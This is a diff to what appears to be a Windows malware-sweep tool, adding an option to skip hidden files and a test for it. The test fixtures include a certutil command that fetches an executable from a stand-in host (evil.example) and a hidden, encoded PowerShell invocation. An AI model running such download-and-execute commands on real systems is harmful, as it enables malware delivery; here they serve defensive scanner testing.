@@ -319,7 +319,7 @@ fn inspect_single_file(
     path: &Path,
     file_name: &str,
     md: &std::fs::Metadata,
-    _options: &SweepOptions,
+    options: &SweepOptions,
     rules: &[CustomRule],
     hidden_counter: &AtomicUsize,
 ) -> (Option<ScoredEntry>, Option<f64>) {
@@ -331,6 +331,9 @@ fn inspect_single_file(
     }
 
     let is_hidden = fsx::is_hidden(md);
+    if !options.include_hidden_dirs && is_hidden {
+        return (None, None);
+    }
     let is_system = fsx::is_system(md);
     if is_hidden || is_system {
         hidden_counter.fetch_add(1, Ordering::Relaxed);
@@ -747,6 +750,9 @@ where
                         if !md.is_file() {
                             continue;
                         }
+                        if !options.include_hidden_dirs && fsx::is_hidden(&md) {
+                            continue;
+                        }
 
                         let count = files_scanned.fetch_add(1, Ordering::Relaxed) + 1;
                         let file_name = entry.file_name().to_string_lossy().into_owned();
@@ -903,6 +909,70 @@ mod tests {
         };
         let r_on = run_sweep(&hidden_on, &cancel, |_| {});
         assert_eq!(r_on.findings.len(), 1);
+    }
+
+    #[cfg(windows)]
+    #[test]
+    fn no_hidden_skips_dot_dirs_and_hidden_attribute_files() {
+        use std::os::windows::ffi::OsStrExt;
+        use windows::core::PCWSTR;
+        use windows::Win32::Storage::FileSystem::{SetFileAttributesW, FILE_ATTRIBUTE_HIDDEN};
+
+        let dir = tempfile::tempdir().unwrap();
+        let dot_dir = dir.path().join(".hidden_dir");
+        std::fs::create_dir_all(&dot_dir).unwrap();
+        std::fs::write(
+            dot_dir.join("dot_drop.bat"),
+            "certutil -urlcache -f http://evil.example/a.exe a.exe",
+        )
+        .unwrap();
+
+        let visible_dir = dir.path().join("visible");
+        std::fs::create_dir_all(&visible_dir).unwrap();
+        let hidden_file = visible_dir.join("attrib_hidden.ps1");
+        std::fs::write(
+            &hidden_file,
+            "powershell -WindowStyle Hidden -EncodedCommand SGVsbG8gV29ybGQ=",
+        )
+        .unwrap();
+        let wide: Vec<u16> = hidden_file
+            .as_os_str()
+            .encode_wide()
+            .chain(std::iter::once(0))
+            .collect();
+        unsafe {
+            SetFileAttributesW(PCWSTR(wide.as_ptr()), FILE_ATTRIBUTE_HIDDEN)
+                .expect("SetFileAttributesW should mark test file hidden");
+        }
+
+        let cancel = Arc::new(AtomicBool::new(false));
+        let hidden_off = SweepOptions {
+            mode: SweepMode::Custom,
+            custom_roots: vec![dir.path().to_path_buf()],
+            include_hidden_dirs: false,
+            scan_ads: false,
+            ..SweepOptions::for_mode(SweepMode::Deep)
+        };
+        let r_off = run_sweep(&hidden_off, &cancel, |_| {});
+        assert!(
+            r_off.findings.is_empty(),
+            "expected --no-hidden to skip both .hidden_dir and FILE_ATTRIBUTE_HIDDEN files, got {:?}",
+            r_off.findings
+        );
+        assert_eq!(r_off.hidden_files_seen, 0);
+
+        let hidden_on = SweepOptions {
+            include_hidden_dirs: true,
+            ..hidden_off
+        };
+        let r_on = run_sweep(&hidden_on, &cancel, |_| {});
+        assert_eq!(
+            r_on.findings.len(),
+            2,
+            "expected both .hidden_dir and FILE_ATTRIBUTE_HIDDEN findings when include_hidden_dirs=true, got {:?}",
+            r_on.findings
+        );
+        assert!(r_on.hidden_files_seen >= 1);
     }
 
     #[cfg(windows)]
